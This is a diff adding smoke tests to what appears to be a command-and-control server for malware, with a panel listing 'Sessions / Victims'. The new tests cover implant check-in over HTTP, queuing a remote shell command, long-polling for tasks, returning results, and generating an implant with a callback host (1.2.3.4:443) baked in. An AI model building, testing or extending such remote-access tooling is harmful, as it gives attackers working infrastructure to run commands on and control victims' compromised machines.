@@ -134,6 +134,20 @@ def main():
     st, r = http("/api/session/wta-smoke-1/command", "POST", {"type": "list", "arg": "."})
     check("new command types accepted", st == 200 and bool(r.get("id")))
 
+    st, r = http("/c2/hello", "POST", {"id": "wta-http-1", "info": {"hostname": "HTTP-PC"}})
+    check("http transport checkin", st == 200 and r.get("id") == "wta-http-1")
+    st, r = http("/api/session/wta-http-1/command", "POST", {"type": "shell", "arg": "id"})
+    cid = r.get("id")
+    st, r = http("/c2/poll?id=wta-http-1")
+    check("http long-poll delivers command", st == 200 and any(c.get("id") == cid for c in r.get("commands", [])))
+    st, r = http("/c2/result", "POST", {"session": "wta-http-1", "id": cid, "ok": True, "data": "http-result"})
+    check("http result accepted", st == 200 and r.get("ok") is True)
+    st, r = http("/api/session/wta-http-1/result/" + cid)
+    check("http result visible to panel", st == 200 and r.get("data") == "http-result")
+
+    st, txt = http("/api/implant?host=1.2.3.4&port=443&transport=http")
+    check("http transport baked into implant", st == 200 and 'Transport = "Http"' in txt)
+
     st, page = http("/")
     check("panel html served", st == 200 and "Sessions / Victims" in page)
 
